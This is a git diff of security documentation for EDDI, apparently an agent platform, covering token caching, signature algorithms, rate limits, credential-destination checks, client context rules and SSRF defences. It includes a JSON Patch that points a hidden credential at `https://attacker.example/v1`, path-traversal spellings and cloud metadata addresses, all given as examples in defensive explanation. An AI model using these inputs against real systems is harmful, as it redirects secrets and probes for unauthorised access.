@@ -78,16 +78,40 @@ The Keycloak admin console is at `http://localhost:8180/admin` — bound to `127
 | `quarkus.oidc.application-type` | Runtime       | `service`                           | Bearer-only mode (no login redirects)           |
 | `authorization.enabled`        | Runtime        | `${quarkus.oidc.tenant-enabled}`    | Fine-grained `@RolesAllowed` authorization      |
 | `quarkus.oidc.token.audience`  | Runtime        | `eddi-backend`                      | The `aud` an access token must carry            |
-| `quarkus.oidc.token-cache.max-size` | Runtime   | `1000`                              | Caches the per-request userinfo lookup (`0` disables) |
-| `quarkus.oidc.token-cache.time-to-live` | Runtime | `3M`                              | How long a cached entry stays valid |
+| `quarkus.oidc.token.signature-algorithm` | Runtime | *(unset: any asymmetric algorithm)* | The one algorithm a token may be signed with — see [Token Signature Algorithm](#token-signature-algorithm) |
+| `quarkus.oidc.token-cache.max-size` | Runtime   | `25000`                             | Caches the per-request userinfo lookup (`0` disables) |
+| `quarkus.oidc.token-cache.time-to-live` | Runtime | `3M`                              | Age after which the clean-up timer removes an entry |
 | `quarkus.oidc.token-cache.clean-up-timer-interval` | Runtime | `5M`                    | How often stale entries are swept |
 
 > **The token cache defers a revocation check, not a validation.** Signature, expiry and
 > audience are verified on every request, before the cache is consulted. What it caches is the
 > userinfo lookup — which doubles as the session-revocation check, since Keycloak refuses
-> userinfo for a logged-out session. So a session killed in Keycloak keeps working here for up
-> to `time-to-live` (3 minutes). Set `max-size=0` to disable the cache and pay a Keycloak
+> userinfo for a logged-out session. Set `max-size=0` to disable the cache and pay a Keycloak
 > round trip per request instead.
+>
+> **Revocation window:** a cached entry is not age-checked when it is read; every
+> `clean-up-timer-interval` the timer removes entries older than `time-to-live`, so an entry
+> lives 3 to 8 minutes from insertion with the shipped values. A session logged out in Keycloak
+> therefore keeps working for 0 to 8 minutes after the logout, and never past its access token's
+> own expiry, which is verified on every request before the cache is read (5 minutes with
+> Keycloak's default tokens), plus any `quarkus.oidc.token.lifespan-grace`, which Quarkus accepts after expiry and EDDI does not set. A shorter `time-to-live` or `clean-up-timer-interval` shortens that
+> window at the price of more userinfo calls; a longer one lengthens it.
+>
+> `max-size` bounds memory. With the clean-up timer running it does not affect the revocation
+> window, and an entry is only added after its token was verified. Without
+> `clean-up-timer-interval` no sweep runs and entries leave only by eviction, so `max-size` would
+> then decide how long a stale entry survives (still bounded by token expiry, plus any `quarkus.oidc.token.lifespan-grace`). The shipped
+> configuration sets the interval; keep it set.
+
+> **Sizing the token cache.** When the cache is full, quarkus-oidc evicts
+> the oldest entry, so a cache smaller than its working set falls back to one userinfo call per
+> request. The working set is every access token first seen within the entry lifetime above —
+> with Keycloak's default 5-minute access tokens, about two entries per concurrently active
+> user. The default of 25,000 covers roughly 12,000 active users. Each entry holds the access
+> token plus the userinfo response and its parsed form, an estimated 3–5 KB, so a full cache
+> takes about 75–125 MB of heap, and only while that many users are active. For more users,
+> raise `QUARKUS_OIDC_TOKEN_CACHE_MAX_SIZE` rather than lengthening `time-to-live`, which would
+> lengthen the revocation window.
 
 > **Audience validation.** Quarkus verifies `aud` on an *access* token only when
 > `quarkus.oidc.token.audience` is set. Without it EDDI accepts any token the realm
@@ -103,6 +127,41 @@ The Keycloak admin console is at `http://localhost:8180/admin` — bound to `127
 >
 > This also applies to the `/v1` adapter when it runs in `authenticated` mode, and to any
 > deployment pointed at its own identity provider rather than the shipped realm.
+
+### Token Signature Algorithm
+
+The identity provider chooses how its tokens are signed, and by default quarkus-oidc accepts any
+asymmetric algorithm the provider's published keys (its JWKS) support: RS256 to RS512, PS256 to
+PS512, ES256 to ES512 and EdDSA. A forged token needs no database access, only the network, so this
+is the signature an attacker who can break a weak key reaches first (see
+[Cryptography](cryptography.md)).
+
+`quarkus.oidc.token.signature-algorithm` (environment variable
+`QUARKUS_OIDC_TOKEN_SIGNATURE_ALGORITHM`) narrows that to **one** algorithm. Accepted values:
+`RS256`, `RS384`, `RS512`, `PS256`, `PS384`, `PS512`, `ES256`, `ES384`, `ES512`, `EDDSA`. Unset, the
+default, keeps today's behaviour. A token signed with any other algorithm answers `401`.
+
+- It is a single value, not a list. Rotating the realm from one algorithm to another means changing
+  it at the same moment, or leaving it unset during the rotation.
+- It does not constrain the **key size**. `RS256` accepts a 2048-bit realm key as readily as a
+  4096-bit one; the size is set where the key is generated.
+- Before setting it, make the provider sign with that algorithm. In Keycloak that is *Realm settings →
+  Tokens → Default signature algorithm*, plus a key of that type under *Realm settings → Keys*.
+  Otherwise every request answers `401`.
+
+**Recommended:** `ES384`, or `RS256` with a realm key of at least 3072 bits, rather than `ES256` or a
+2048-bit RSA key. EDDI does not warn at startup about a weak issuer key: the key set quarkus-oidc
+loads is internal to it, and fetching the JWKS a second time would run with different TLS and proxy
+settings than quarkus-oidc's own. Check it by hand instead — the key set is public:
+
+```bash
+# jwks_uri from the discovery document, then each key's type, curve and RSA size
+JWKS=$(curl -s "$QUARKUS_OIDC_AUTH_SERVER_URL/.well-known/openid-configuration" | jq -r .jwks_uri)
+curl -s "$JWKS" | jq '.keys[] | select(.use != "enc") | {kid, kty, alg, crv, rsa_bits: (if .n then ((.n | length) * 6) else null end)}'
+```
+
+`crv: "P-256"`, or `rsa_bits` near 2048, is the weak case. (`rsa_bits` is estimated from the length
+of the base64url modulus, so it can read a few bits high: 2048 shows as 2052, 4096 as 4098.)
 
 > **Important:** `quarkus.oidc.enabled` is a **build-time** property — it cannot be changed at container start. The OIDC extension must always be active in the binary. Use `quarkus.oidc.tenant-enabled` (runtime) to toggle auth on/off via environment variables.
 
@@ -293,12 +352,17 @@ stay behind the catch-all. What protects it:
   is compared character by character.
 - **No enumeration**: a malformed (never looked up), unknown, expired or revoked
   token gets the same `404`. Links expire after 1–90 days and can be revoked.
-- **Rate limits** per node, ordered so that junk never costs a real link: a
-  malformed token is a 404 before any limit; a token not recently found is
-  charged, before its database lookup, to 10 lookups a minute per client
-  address and 60 in all (refunded when it turns out to be live); only a found
-  link is charged to its 30 reads a minute and the 300 a minute for all found
-  reports. `429` with `Retry-After` beyond. The client address is the remote
+- **Rate limits** per node, ordered so that junk never costs a link already
+  being read: a malformed token is a 404 before any limit, and so is one the
+  node looked up and did not find in the last 10 minutes (a negative cache, so
+  the same junk sent again costs neither a lookup nor a limit); a token not recently
+  found is charged, before its database lookup, to 10 lookups a minute per
+  client address and 60 in all (refunded when it turns out to be live); only a
+  found link is charged to its 30 reads a minute and the 300 a minute for all
+  found reports. `429` with `Retry-After` beyond. The lookup limit for all
+  clients is shared per node: while it is used up, the **first** read on that
+  node of a link not read there in the last 10 minutes can be refused with
+  `429` as well; a link already being read is not affected. The client address is the remote
   address as Quarkus resolves it — a forwarded one only from a proxy in
   `quarkus.http.proxy.trusted-proxies`, never a raw `X-Forwarded-For`.
 - **The creator's authority is re-checked on every read**: where workspaces
@@ -318,15 +382,27 @@ stay behind the catch-all. What protects it:
   conversation ids, user ids, series, hints or marker ids; `quality` only when
   the creator could read the agent's ratings.
 - **Headers**: `Cache-Control: no-store`, `Referrer-Policy: no-referrer` (the
-  token is in the page URL; it replaces the deployment-wide value instead of
+  token is in the request URL; it replaces the deployment-wide value instead of
   adding a second header), `X-Robots-Tag: noindex`; no cookie, no CORS of its
   own.
-- **The token is in the URL path** — of the report, `/health/reports/<token>`,
-  and of the Manager page the link's URL names,
-  `/manage/health-report/<token>`. EDDI scrubs it from its trace spans on both
-  paths (`HealthReportSpanScrubber`); a reverse proxy's access log is the
-  proxy's to mask — exclude both `/manage/health-report/` and
-  `/health/reports/`, or redact the token segment.
+- **The link itself keeps the token in its fragment.** A link is
+  `/manage/health-report#<token>`; a browser never sends a fragment, so the
+  request for that page and its referrer carry no token. That Manager page is
+  routed outside the Manager's sign-in, so it never redirects to the identity
+  provider with its address, and EDDI serves it with `Referrer-Policy:
+  no-referrer` and `X-Robots-Tag: noindex`. It reads the report without
+  credentials.
+- **The report read has the token in its URL path** (`/health/reports/<token>`).
+  EDDI scrubs it from its trace spans (`HealthReportSpanScrubber`); a reverse
+  proxy's access log is the proxy's to mask — exclude `/health/reports/` or
+  redact the segment.
+- **Links handed out before the fragment form still carry the token in the
+  path** of the Manager page, `/manage/health-report/<token>` (EDDI serves the
+  same page there, and the report API accepts the token as long as the link is
+  live). Keep excluding or redacting `/manage/health-report/` in the proxy's
+  access log until every such link has expired or been revoked (at most 90
+  days after the last one was created); revoking a link retires its token
+  sooner.
 - Creation and revocation need `EDIT` on the agent and are logged and recorded
   in the audit ledger without the token. The Platform Operator cannot create
   or revoke links (its tool results are kept in conversation memory and the
@@ -342,6 +418,8 @@ A valid token from your realm is not, by itself, a reason to answer. Two layers 
 
 - **`quarkus.security.jaxrs.deny-unannotated-endpoints=true`.** A JAX-RS resource method with no security annotation — `@RolesAllowed`, `@PermitAll`, `@Authenticated` or `@DenyAll`, on the method, its class, or the resource interface — is refused to everyone. Every deliberately public endpoint says so with `@PermitAll`: the SPA shells (`/manage`, `/chat`, `/welcome`, `/workforce`), the OAuth callback `/connections/callback`, the Slack webhook (signature-verified in the handler) and A2A discovery. `EndpointSecurityAnnotationsTest` walks every compiled resource and fails the build on a method that says nothing, so the safe default cannot turn into an outage. Like every rule here it applies only while authorization is on.
 - **Roles on the surfaces that used to ask only for a token:** `/q/metrics` and the API description (table above), `GET /a2a/agents` (`eddi-admin`, `eddi-editor`, `eddi-user` — the tier the A2A JSON-RPC endpoint requires), the per-conversation `/conversationstore/conversations/**` operations (any EDDI role, on top of the owner check), and `/v1` in `authenticated` mode — see below.
+
+**`/v1` in permit mode only takes canonical paths.** With OIDC on and `eddi.openai-compat.http-policy=permit`, `OpenAiPermitModeAuthMechanism` gives `/v1` requests the anonymous identity so OIDC never sees the adapter's shared key; it verifies and grants nothing. It acts only on a path that is already canonical and lies under `/v1` both as the router reads it and fully normalized: a matrix parameter (`;`), an empty or dot segment, a backslash or NUL, or a percent-encoded slash, backslash, dot, semicolon, percent sign or NUL leaves the request to OIDC (fail closed: such a spelling may be routed outside `/v1`). One visible effect: `GET /v1/models/{id}` with an agent name containing `/`, `%`, `;` or `\`, which OpenAI SDKs send percent-encoded (`/v1/models/Sales%2FSupport`), gets OIDC's `401` instead of the adapter's answer; address the agent by its canonical id (see [Open WebUI integration](open-webui-integration.md)). That check is the mechanism's own: Quarkus 4.0.2.1 additionally answers `400` before authentication to paths that become a dot segment, backslash or NUL after decoding, or that combine `%2F` with a matrix parameter, but EDDI does not rely on it. `OpenAiPermitModePathTraversalIT` sends traversal spellings such as `/v1/..%2fagentstore/...` and `/v1/%2e%2e/agentstore/...` to a booted instance with OIDC on and checks that none reaches a protected resource without a token.
 
 **`/v1` in OIDC mode.** With `eddi.openai-compat.http-policy=authenticated`, `OpenAiAuthFilter` requires `eddi-admin`, `eddi-editor` or `eddi-user` — the roles `POST /agents/{id}/start` and A2A require — and answers `403` (`insufficient_permissions`) to any other token. The default `permit` mode is unchanged: its credential is the shared API key, and the caller is Open WebUI acting for its own users, who hold no EDDI identity.
 
@@ -366,7 +444,7 @@ A reference — `${vault:…}`, `${vars:…}`, `${connection:…}`, `${caller:�
 
 **A document carrying the marker is never stored.** Every write to these seven stores — create, update, JSON Patch, duplicate — and every import or upgrade that creates one directly answers `400` with `{"error": "bad_request", "message": …, "fields": [<paths>]}` when any string in the document contains `<redacted: ` (the whole-value marker and the in-string `<redacted: credential>` both begin with it), for administrators too. Re-enter the credential or replace it with a `${vault:…}` reference. Without this, an editor who opened a configuration in the Manager and saved it would silently replace the stored key with the marker. The store deliberately does not merge the stored literal back in either, because that would let an editor move the marker next to a host of their choosing. Move such literals into the vault.
 
-**A patch cannot point a hidden credential somewhere else.** A JSON Patch by anyone but `eddi-admin` keeps every literal it does not touch, so it is also held to the credential's destination: when a hidden literal stays in place and a destination field of an object enclosing it changes — is added, removed or modified — the patch answers `400` naming that field (never the value). Destination fields are those whose name ends like a URL (`*Url`, `*Uri`, `*Endpoint`, `*Host`, `*Hostname` — `targetServerUrl`, `baseUrl`, `serverUrl`, Vertex's `apiEndpoint`, `smtpHost`, …), a `path` that names its own host (contains `://` or starts with `http`, as the httpcalls executor reads it), and the fields that pick the vendor or connection (`type`, `storeType`, `*Provider`, `port` / `*Port`, `useTls`, `region` — the OpenAI-compatible providers derive their base URL from it); a URL counts by its origin, so another path on the same host is not a change. `CredentialDestinationsTest` lists every such parameter of the LLM builders, embedding and vector-store factories, MCP calls, httpcalls and email channels. Without this, `[{"op":"add","path":"/tasks/0/parameters/baseUrl","value":"https://attacker.example/v1"}]` paired the administrator's key with the editor's endpoint and the next turn sent it there. The credential is followed through array shifts by its own position, not its old index. Replace or remove the credential in the same patch to change where it goes, or leave the change to an administrator. A `${vault:…}` reference is not hidden and is not held to this: a vault entry's `allowedHosts` decides where its secret may go. Agent upgrade and sync apply the same rule (`CredentialDestinations`) when they restore a target's own value into an export's placeholder, including a changed provider `type`, `port` or `useTls`.
+**A patch cannot point a hidden credential somewhere else.** A JSON Patch by anyone but `eddi-admin` keeps every literal it does not touch, so it is also held to the credential's destination: when a hidden literal stays in place and a destination field of an object enclosing it changes — is added, removed or modified — the patch answers `400` naming that field (never the value). Destination fields are those whose name ends like a URL (`*Url`, `*Uri`, `*Endpoint`, `*Host`, `*Hostname` — `targetServerUrl`, `baseUrl`, `serverUrl`, Vertex's `apiEndpoint`, `smtpHost`, …), a `path` that names its own host (contains `://` or starts with `http`, as the httpcalls executor reads it), and the fields that pick the vendor or connection (`type`, `storeType`, `*Provider`, `port` / `*Port`, `useTls`, `region` — the OpenAI-compatible providers derive their base URL from it); a URL counts by its origin, so another path on the same host is not a change. `CredentialDestinationsTest` lists every such parameter of the LLM builders, embedding and vector-store factories, MCP calls, httpcalls and email channels. Without this, `[{"op":"add","path":"/tasks/0/parameters/baseUrl","value":"https://attacker.example/v1"}]` paired the administrator's key with the editor's endpoint and the next turn sent it there. The credential is followed through array shifts by its own position, not its old index. An LLM task's `modelCascade` steps are judged on the model call each step really makes — the task's `parameters` with the step's merged over them, and the task's `type` when the step names none — so a step of the task's provider added or changed with its own `baseUrl` cannot carry the task's hidden key elsewhere, and a changed task `baseUrl` or `type` cannot carry a step's hidden key elsewhere; a step on an endpoint the task, or a step that already inherited the key, already uses, or one with a key of its own, is a plain edit. A step whose `type` literally names another provider inherits no credential or endpoint from its task at run time, so it is not held to the task's key; a step `type` that is still a variable or template may resolve to the task's provider and is judged as inheriting. Replace or remove the credential in the same patch to change where it goes, or leave the change to an administrator. A `${vault:…}` reference is not hidden and is not held to this: a vault entry's `allowedHosts` decides where its secret may go. Agent upgrade and sync apply the same rule (`CredentialDestinations`) when they restore a target's own value into an export's placeholder, including a changed provider `type`, `port` or `useTls` and the cascade inheritance above: a source task whose cascade steps reach an endpoint the target task does not keeps its placeholders. An agent's review reason codes and capability attributes, and a group's review reason codes and phase categories, are labels keyed by designer-chosen names; the redacted read leaves them as they are, so a code named `LEAKED_SECRET` is not mistaken for a credential.
 
 **Agents and groups.** An agent's `dream.parameters` and legacy channel connector still accept a literal on save (logged as a warning naming the path, like an LLM task's key), so stored agents keep saving. A group's `lessonConfig.consolidation.parameters` refuses a new literal credential or `${connection:…}` reference at save, as a SERVICE judge's `parameters` already does; a literal identical to the one the stored version already holds under the same key is carried over. Server-side work that writes an agent back — re-pointing a workflow, the cascade, setup-api sync, upgrade — reads it unredacted, with the same access check. Setup-api sync also reads the LLM config it rewrites unredacted; when the generated httpcalls' recorded auth header is a literal the caller reads redacted and the request passes no `apiAuth`, the sync is refused before anything is written (it used to vault the marker as the new secret, or write it into the headers). Workflow step `config` maps hold a resource `uri` and task flags; no step type reads a credential from them.
 
@@ -383,6 +461,8 @@ Some LLM settings reach further than the agent they configure, so with `authoriz
 - **Content logging** — `logRequests`, `logResponses`, `logRequestsAndResponses` write prompts and responses, other users' conversations included, to the server log. Anything but an explicit `false` counts as on. `eddi.llm.content-logging.editors-allowed=true` lets editors set them.
 
 The check is a scan of the whole document, so a provider counts wherever it is named: an LLM task, a cascade step, a judge, a guardrail's `provider` parameter, a summary's `llmProvider`, a RAG's `embeddingProvider`, an agent's Dream settings and a group's LLM settings (context-window and stance summaries, lesson consolidation). It runs on REST create, update, JSON Patch and duplicate of LLM, RAG, agent and group configurations, on every resource an import or upgrade creates directly, and on `setup_agent`, which writes through the LLM store.
+
+`create_sub_agent` writes the sub-agent's LLM configuration through the same store, with the credential of the person whose turn it is (on a replayed approved call, the approver's). So a sub-agent on a restricted provider — even the parent's own, the only one the tool accepts — or, with `eddi.setup.llm.log-conversation-content=true` and `eddi.llm.content-logging.editors-allowed` off, any sub-agent, can only be created in a turn of an `eddi-admin`. The tool refuses anyone else up front with a message saying so, before setup writes anything.
 
 **A provider must be named literally.** An LLM task's, cascade step's and judge's `type` is expanded through `${vars:…}` at run time, so a provider field holding a variable or a template (`${vars:p}`, `{context.p}`) is refused from a non-administrator like a restricted provider — matching is case- and whitespace-insensitive, so `" Bedrock "` counts too. Independently of who wrote the config, and whether or not `authorization.enabled` is set, a type that reaches a restricted provider only through a variable is not resolved when the model is built: the registry refuses it as an unsupported type (`ProviderTypes`). And `create_sub_agent` never lets the model pick a restricted provider other than its parent's own, whatever `allowedModels` lists.
 
@@ -568,6 +648,15 @@ A tool call that carries a file out of the deployment, or adds a document to a t
 - **Bound to the call.** The arguments of a mandatory call cannot be amended at approval, and a reissue of an executed one needs a new approval.
 - **Residual risk.** The hook covers file *arguments*. An agent that can read a document and also holds outbound tools (HTTP calls, A2A, MCP) can still send the document's *text*; the control for that is which tools the designer gives such an agent, plus the ordinary tool approvals.
 
+**A2A outbound files** are the first path that uses it ([A2A — Sending files to a peer](a2a-protocol.md#sending-files-to-a-peer)). Every byte of a file that leaves for a peer comes out of `EgressGate`, the one place the decision is made — the A2A sender takes nothing but the gate's `ClearedFile`s, which no other code can construct. The gate requires, in this order and all at once:
+
+- **Designer opt-in** (the peer's `files.allow`), and **an approval to ask for**: tool HITL on and the agent's *effective* tool-approval config with a non-empty `requireApproval`. Without the latter the `attachments` argument is not even offered (design question Q5: unavailable, not operator-overridable).
+- **The approval itself.** The tool's mandatory rule (`file-egress`, `ANY_PERMITTED_APPROVER`) pauses every call whose `attachments` is non-empty — or unreadable: the rule and the executor share one strict parser, which also refuses duplicate keys, so the paused call and the executed call cannot be read differently. The gate then refuses unless the call is running as the approved execution of a mandatorily gated call (`ApprovedCallScope.attribution()`), so a call that reached the executor any other way sends nothing.
+- **Per file, on the root:** an exact listed name (never a listing number), a whole file (no page ranges yet), not withheld, readable, and owned by this conversation or its own user. A file another user owns never leaves; a team file only with the team's `allowExternalShare`, which defaults to refusing until the team library ships it. One refusal refuses the call: an approver approved the call with every file it names.
+- **Bounded:** the peer's media types, `eddi.attachments.max-per-turn` files and `eddi.a2a.files.outbound.max-bytes-per-call` bytes per call (a peer may only lower it), checked on the listed sizes and again on the loaded bytes.
+- **Inline bytes only.** There is no code path that puts a URL into an outbound file part, so no peer is ever handed a link into this deployment. A pre-0.2 peer gets no files at all.
+- **Recorded** in the conversation's audit ledger (`attachment.egress`: destination, media types, sizes, approver; no names, refs or bytes) and counted in `eddi_a2a_files_total{direction="outbound"}`.
+
 ---
 
 ### Files between conversations
@@ -582,6 +671,21 @@ A stored attachment's `storageRef` is a capability: whoever holds it, and a conv
 A grant is on the file's root and lets the receiving conversation read the whole file through `readAttachment`. See [attachments-guide.md → Sharing between agents](attachments-guide.md#sharing-between-agents--the-rule).
 
 **Delegation** (`converse_with_agent` with `attachments`, opt-in per agent with `documents.sharing.delegation`) calls `share()`. Its target is the conversation the call starts, or one the calling conversation started earlier, as recorded on its own steps (`delegation:started`). A model-supplied `conversationId` it did not start gets no file, even when the same user owns it: ownership says nothing about which agent sits behind the conversation now. The hop count travels in the reserved context key `attachmentShareDepth`, and the sender's hop limit in `attachmentShareDepthMax` — a delegate applies the stricter of that and its own `maxDepth`, so a looser delegate cannot carry a file further than the agent that first shared it allowed. Clients can set neither unless an operator permits `attachmentShareDepth`, which permits its extension too (`eddi.conversation.client-context.permitted-reserved-keys`). A delegate that can read a file and also holds outbound tools can still send its text elsewhere; which tools such an agent gets is the designer's control.
+
+---
+
+### Client turn context
+
+A chat client sends `context` with a conversation start and with every turn (`POST /agents/{agentId}/start`, `POST /agents/{conversationId}`, its streaming twin, managed conversations — role `eddi-user`, or anyone when authentication is off). Context is a map of named, typed values that templates and behavior rules read, so it is untrusted input with a long reach. What a client may send, enforced by `ClientContextGuard` and `RestAgentEngine` at those entry points:
+
+- **No engine-reserved keys.** The keys EDDI sets when it drives a conversation itself (`groupId`, `delegationDepth`, `selfContinuation`, …), and any key that starts with one, are dropped. See [Reserved Context Keys](passing-context-information.md#reserved-context-keys).
+- **No agent reply.** An `output*` entry of type `object` is how an httpcall's `postResponse` hands the output step the agent's reply. From a client it would put the client's text into the conversation log as the agent's message, so it is dropped too. The output step decides what counts as a reply with the same predicate the guard drops, so the two cannot drift apart.
+- **No `inputFiles`.** The legacy multimodal key turned client URLs into model content parts with no URL check, and Ollama's client fetched them from inside the EDDI JVM — loopback ports, `file:` URLs, each with a distinguishable error. It is refused with `400 INVALID_CONTEXT`; files go through the `attachment_<n>` pipeline, which checks every URL ([SSRF Protection](#ssrf-protection--urlvalidationutils)) before downloading it or handing it to a provider that fetches by URL. Turns stored with `inputFiles` earlier are shown in the log (http and https only, malformed entries skipped) and never sent to a model.
+- **Bounded size.** 100 entries, 200,000 characters per value and 500,000 in all by default (`eddi.conversation.client-context.max-entries` / `max-entry-chars` / `max-total-chars`), answered `413 input_too_large` before the turn runs, the managed endpoint included. The entry count is there because every entry is stored as a datum of its own: 120,000 empty entries (432,012 characters) made one turn too large for a MongoDB document, and the turn was lost while the client got `200`. These limits bound one turn; a conversation that grows over many turns is a matter for the conversation's own size limit. Without them a context value as large as the HTTP body limit was stored with the turn — in the step and in the turn's output, the copy clients read. (A third copy, the step datum's one-element `possibleResults`, is no longer written.)
+- **No NUL in keys.** A context key, or a key inside an object value at any depth, that contains U+0000 is refused with `400 INVALID_CONTEXT`: on MongoDB such a key is a BSON field name, which cannot hold the character, so the turn would run and then fail to save. A NUL in a *value* is accepted (PostgreSQL stores U+FFFD in its place, see [Architecture](architecture.md#differences-the-postgresql-boundary-hides)).
+- **No engine names.** Context entries are also placed at the **top level** of the template data (`{language}` as well as `{context.language}`), but never under a name the engine fills: `vars`, `snippets`, `properties`, `memory`, `conversationLog` and `context` itself. A client entry named `vars` therefore cannot stand in for the deployment's global variables — an httpcall URL built from `{vars.apiHost}` stays the operator's — nor `properties` for a conversation's properties on a turn before the first one is set. The entry stays readable as `{context.vars}`. For `userInfo` and `conversationInfo` a client object is kept (as a copy) without its `userId` / `conversationId` / `agentId` / `agentVersion`, and the engine writes its own over it; those four are never the client's, even on a turn where the engine has no value for one, and a client value that is not an object is ignored, so it cannot blank them. (Until 2026-12 a context entry won over `vars` and `snippets`; see `MemoryItemConverter`.)
+
+Context EDDI itself puts into a conversation — a group member's transcript, a schedule's fire, an inbound mail or webhook event — reaches `IConversationService` directly and is not subject to these client rules.
 
 ---
 
@@ -827,7 +931,7 @@ Server-Side Request Forgery (SSRF) occurs when an attacker tricks a server-side 
 > hosts to the list, because with protection on an in-cluster Service name is
 > refused: an httpCall's API, an Ollama at `http://ollama.<ns>.svc:11434`, the
 > chart's PostgreSQL used as a pgvector store. **Upgrading a chart install that has
-> `ingress.enabled` or `eddi.oidc.enabled` turns protection on** (chart 2.15.0), so
+> `ingress.enabled` or `eddi.oidc.enabled` turns protection on** (chart 3.0.0), so
 > those calls start failing after the upgrade unless their hosts are listed first.
 > An in-cluster MCP server or A2A peer can be listed like any other host on an image
 > that carries the MCP and A2A allow-list support described above. Images up to and
@@ -890,7 +994,19 @@ Server-Side Request Forgery (SSRF) occurs when an attacker tricks a server-side 
 > reference chain at most 16 deep) and inlines the referenced node before
 > parsing, so swagger-parser is handed internal (`#/…`) references only and
 > never opens a connection. A reference that cannot be fetched under the policy
-> refuses the spec, with the reason. Until this release swagger-parser fetched
+> refuses the spec, with the reason. A `$ref` is written by the document's
+> publisher, not by the editor, so one that names a host on another origin than
+> the document holding it must be a public address, an
+> `eddi.security.ssrf-protection.allowed-hosts` entry or this deployment
+> **whatever `eddi.security.ssrf-protection.enabled` says** — the rule
+> swagger-parser's own resolver applied before. A reference on the same origin
+> as its document is held to the deployment's policy like the spec itself, so a
+> multi-file spec on an internal host still resolves. The rule checks the
+> reference's URL and, when the reference was redirected, the URL its content
+> was finally read from, so a public reference that redirects to a loopback or
+> private address is refused before anything from it is used; the hops in
+> between get the deployment's policy, as the spec's do. Until this release
+> swagger-parser fetched
 > `$ref`s with its own client, whose deny-list missed `100.64.0.0/10` (Alibaba's
 > `100.100.100.200`), Azure's `168.63.129.16` and OCI's `192.0.0.192`, ignored
 > `eddi.security.ssrf-protection.*`, resolved the host again after checking it,
@@ -970,7 +1086,7 @@ The checks above resolve the host; the HTTP client then resolves it **again** to
 | httpcalls (Vert.x client, `HttpClientModule`) | Before a byte of the request is written, the address the connection **actually reached** is checked — first request, pooled connection and every redirect hop alike. A metadata or link-local peer is refused always; with `eddi.security.ssrf-protection.enabled=true`, a loopback, private or internal peer is refused unless the request's host is on `eddi.security.ssrf-protection.allowed-hosts`. With protection off, a redirect hop may connect to a private or loopback peer only when the hop before it connected to that same class (or the host is allow-listed) — the "no step into a more private class" rule, applied to the connected peer as well as the name. | Nothing for the address check |
 | `OutboundHttp` on the Vert.x engine (`eddi.http.outbound.<profile>.engine=vertx`; the `apicalls` profile's default, which nothing sends through yet) | As on the JDK engine below, **plus** the address the connection actually reached is checked before a byte of the request is written, on every hop and every pooled connection: a `STRICT` hop refuses a loopback, private, link-local or metadata peer, a `METADATA_ONLY` hop a metadata or link-local one (`ConnectedPeers`). The request fails and its connection is closed, which evicts it from the pool, so no later request is sent over it; a pooled connection is checked again by each request it is handed to. | Nothing for the address check — except through a forward proxy, whose connection's peer is the proxy; there only the post-exchange recheck applies |
 | `OutboundHttp` (LLM tools, crawler, attachments, A2A, OpenAPI specs) | The hop's check runs a second time once the response headers are in. The connection's own lookup is the one the cache now holds, so a target that has turned private, or into the metadata service, is refused and its response discarded before it reaches the caller or a redirect. | The request itself was sent (a blind request, no response). An exchange slower than the cache lifetime, or `networkaddress.cache.ttl=0`, defeats the second look; EDDI logs a warning at startup when the cache is disabled. A pooled connection opened under a laxer policy for the same host is not re-checked |
-| LLM providers and embedding models (langchain4j JDK client, `BoundedJdkHttpClient`) | Models are cached for as long as they are used, so the endpoint is validated when the model is built **and** again before every request the cached client sends (OpenAI, OpenAI-compatible presets, Ollama, Anthropic, Gemini, Mistral; OpenAI, Ollama, Gemini and Mistral embeddings; the Chroma vector store). | The same cache-expiry window as any pre-connect check. Providers built on their own SDK transport (Azure, Bedrock, Vertex, Oracle, Hugging Face; the other embedding providers) and the other vector stores are checked at build time only. A MongoDB Atlas store's checks cover the hosts its connection string names and its `proxyHost`; replica-set members the driver discovers from those seeds are not re-checked, so list only seeds you trust |
+| LLM providers and embedding models (langchain4j JDK client, `BoundedJdkHttpClient`) | Models are cached for as long as they are used, so the endpoint is validated when the model is built **and** again before every request the cached client sends (OpenAI, OpenAI-compatible presets, Ollama, Anthropic, Gemini, Mistral; OpenAI, Ollama, Gemini and Mistral embeddings; the Chroma vector store). | The same cache-expiry window as any pre-connect check. Providers built on their own SDK transport (Azure, Bedrock, Vertex, Oracle, Hugging Face; the other embedding providers) and the other vector stores are checked at build time only. A MongoDB Atlas store's checks cover the hosts its connection string names and its `proxyHost`; replica-set members the driver discovers from those seeds are not re-checked, so list only seeds you trust. Its credential must be a user name and password (`SCRAM-SHA-1`, `SCRAM-SHA-256`, `PLAIN`): `MONGODB-OIDC`, `MONGODB-AWS`, `GSSAPI` and `MONGODB-X509` would authenticate with the EDDI host's own cloud, Kerberos or certificate identity to whatever server the string names, so they and any `authMechanismProperties` are refused. An existing knowledge base that uses one stops working until it uses a password, or until an administrator lists the mechanism in `eddi.rag.mongodb-atlas.allowed-auth-mechanisms` |
 | Any path through the forward proxy (`eddi.http.outbound.proxy.*`) | None of the above can help: the proxy resolves the target name itself and connects wherever its own answer points, so EDDI's checks — and the post-exchange recheck, which looks up the target host itself — rest on a lookup the proxy need not share (split-horizon DNS, or a rebinding name answering the two resolvers differently). EDDI logs a `WARN` at startup when a proxy is configured while `eddi.security.ssrf-protection.enabled=true`. | Everything: **the proxy must enforce the egress deny list itself** — loopback, private, CGNAT (`100.64.0.0/10`), link-local, unique-local and the cloud metadata addresses listed above. Proxy routing is unchanged |
 | MCP servers (langchain4j transport on `BoundedJdkHttpClient`, `McpToolProviderManager`) | The server URL is validated on every discovery, a cache hit included, and again by the transport's HTTP client before each request — handshake, `tools/list`, every tool call — is sent. The same client caps each response at `eddi.llm.max-response-bytes`, and a paginated listing at `eddi.mcp.list.max-pages` pages, `eddi.mcp.list.max-items` entries and `eddi.mcp.list.deadline-ms` (see [MCP Client](mcp-client.md#what-is-governed)). | The same cache-expiry window as any pre-connect check; the transport exposes no connected address to check after the fact |
 
@@ -1022,7 +1138,7 @@ stored, unauthenticated senders without memory, the sender in the thread key (hi
 | Threat | Guard |
 |---|---|
 | Backscatter to a forged `From` | `requireAuthentication` is forced on: an unauthenticated mail never reaches a turn. The reply decision (`EmailReplyRecipients`) also requires an authenticated email identity (never `email-anon:`) and the `aligned-pass` verdict on the answered mail's step, so a reply cannot be produced even for a turn that should not have run |
-| The model choosing a recipient | No tool or output field names one. The one recipient is the authenticated `From` of the answered mail (from the ledger, cross-checked with the step); never `Cc`; the `Reply-To` only with `honorReplyTo` and exactly one address (warned at save) |
